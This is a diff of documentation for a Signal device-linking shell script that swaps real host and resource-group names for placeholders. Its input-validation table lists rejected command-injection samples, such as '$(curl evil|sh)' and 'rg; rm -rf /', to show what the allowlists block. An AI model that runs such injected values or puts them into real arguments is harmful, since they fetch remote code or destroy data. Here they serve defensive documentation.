@@ -94,8 +94,8 @@ side effects.
 
 | Input              | Allowlist                     | Examples accepted                              | Examples rejected                       |
 | ------------------ | ----------------------------- | ---------------------------------------------- | --------------------------------------- |
-| `--host`           | `^[A-Za-z0-9._-]+$`           | `local`, `deva`, `ia3.internal`                | `x;reboot`, `$(curl evil|sh)`           |
-| `--resource-group` | `^[A-Za-z0-9._()-]+$`         | `rysweet-linux-vm-pool`, `my_rg(prod)`         | `rg; rm -rf /`                          |
+| `--host`           | `^[A-Za-z0-9._-]+$`           | `local`, `demo`, `vm.example`                  | `x;reboot`, `$(curl evil|sh)`           |
+| `--resource-group` | `^[A-Za-z0-9._()-]+$`         | `demo-pool`, `my_rg(prod)`                     | `rg; rm -rf /`                          |
 | `--group`          | `^[A-Za-z0-9._ -]+$`          | `amplihack`, `"amplihack fleet"`               | `a","evil":"`                           |
 | `--phone`          | `^\+[1-9][0-9]{7,14}$`        | `+15551234567`                                 | `15551234567` (no `+`), `+1 555; id`    |
 
@@ -156,8 +156,8 @@ only the short `sgnl://` URI crosses the network:
 
 ```bash
 amplifier-bundle/skills/signal-setup/scripts/signal-setup.sh \
-  --host deva --phone +15551234567 \
-  --resource-group rysweet-linux-vm-pool
+  --host demo --phone +15551234567 \
+  --resource-group demo-pool
 ```
 
 Requirements: `az` logged in with `az vm run-command` rights on the RG, and
@@ -172,13 +172,13 @@ Requirements: `az` logged in with `az vm run-command` rights on the RG, and
 Skip the confirmation prompt when you have already opened the scan screen:
 
 ```bash
-scripts/signal-setup.sh --host dev -y --phone +15551234567
+scripts/signal-setup.sh --host vm -y --phone +15551234567
 ```
 
 ### Tutorial 4: Link only, skip the daemon/group/post-test
 
 ```bash
-scripts/signal-setup.sh --host dev --no-daemon
+scripts/signal-setup.sh --host vm --no-daemon
 ```
 
 Useful when the amplihack channel wiring is handled elsewhere, or you only need
@@ -229,13 +229,13 @@ Daemon post-test success:
 
 Almost always the **expired-QR / 60-second-window** failure. Signal's
 provisioning websocket closes with server code **1001 at ~+60s** after the QR is
-minted. Any delivery path slower than a few seconds expires the QR.
+minted. A relay can use up the scan window.
 
 **Fix:**
 
 1. Open the phone's scan screen **first**, then run the command.
 2. Scan the terminal QR **immediately** when it prints.
-3. Never route the QR through Signal itself (the deprecated slow path).
+3. Never route the QR through Signal itself.
 4. For remote hosts, keep using in-terminal local rendering (the default) — do
    not relay the QR through a remote daemon.
 
@@ -252,7 +252,7 @@ the script tries to re-mint an already-linked host, raise the budget:
 
 ```bash
 SIGNAL_SETUP_VERIFY_TIMEOUT_SECONDS=120 \
-  scripts/signal-setup.sh --host deva --phone +15551234567
+  scripts/signal-setup.sh --host demo --phone +15551234567
 ```
 
 ### "Multiple Signal accounts found"
